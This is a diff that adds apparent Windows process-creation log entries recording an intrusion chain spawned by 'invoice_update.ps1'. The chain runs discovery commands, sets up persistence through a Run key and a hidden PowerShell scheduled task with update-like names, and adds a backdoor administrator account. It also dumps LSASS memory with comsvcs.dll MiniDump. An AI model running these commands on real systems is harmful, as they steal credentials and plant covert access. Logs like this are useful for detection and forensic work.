@@ -1,0 +1,10 @@
+{"t":"2026-12-21T14:48:38.258+0700","g":"{c70dfed4-d9d5-6b28-9307-000000001900}","p":"{c70dfed4-8f19-6b27-9003-000000001900}","img":"rundll32.exe","cmd":"\\\"C:\\\\WINDOWS\\\\system32\\\\rundll32.exe\\\" C:\\\\Windows\\\\System32\\\\comsvcs.dll MiniDump 904 C:\\\\Users\\\\Public\\\\lsass.dmp full"}
+== children of invoice_update.ps1
+{"t":"2026-12-21T14:44:45.907+0700","img":"whoami.exe","cmd":"\\\"C:\\\\WINDOWS\\\\system32\\\\whoami.exe\\\" /all"}
+{"t":"2026-12-21T14:44:45.939+0700","img":"net.exe","cmd":"\\\"C:\\\\WINDOWS\\\\system32\\\\net.exe\\\" user"}
+{"t":"2026-12-21T14:44:45.981+0700","img":"net.exe","cmd":"\\\"C:\\\\WINDOWS\\\\system32\\\\net.exe\\\" localgroup administrators"}
+{"t":"2026-12-21T14:44:46.031+0700","img":"ipconfig.exe","cmd":"\\\"C:\\\\WINDOWS\\\\system32\\\\ipconfig.exe\\\" /all"}
+{"t":"2026-12-21T14:44:46.805+0700","img":"reg.exe","cmd":"\\\"C:\\\\WINDOWS\\\\system32\\\\reg.exe\\\" add HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run /v OneDriveUpdate /d C:\\\\Users\\\\Public\\\\invoice_update."}
+{"t":"2026-12-21T14:44:46.874+0700","img":"schtasks.exe","cmd":"\\\"C:\\\\WINDOWS\\\\system32\\\\schtasks.exe\\\" /create /tn MicrosoftEdgeUpdateCheck /sc onlogon /tr \\\"powershell -w hidden -File C:\\\\Users\\\\Public\\\\invoice_u"}
+{"t":"2026-12-21T14:44:47.065+0700","img":"net.exe","cmd":"\\\"C:\\\\WINDOWS\\\\system32\\\\net.exe\\\" user svc_backup <redacted> /add"}
+{"t":"2026-12-21T14:45:13.464+0700","img":"net.exe","cmd":"\\\"C:\\\\WINDOWS\\\\system32\\\\net.exe\\\" localgroup administrators svc_backup /add"}
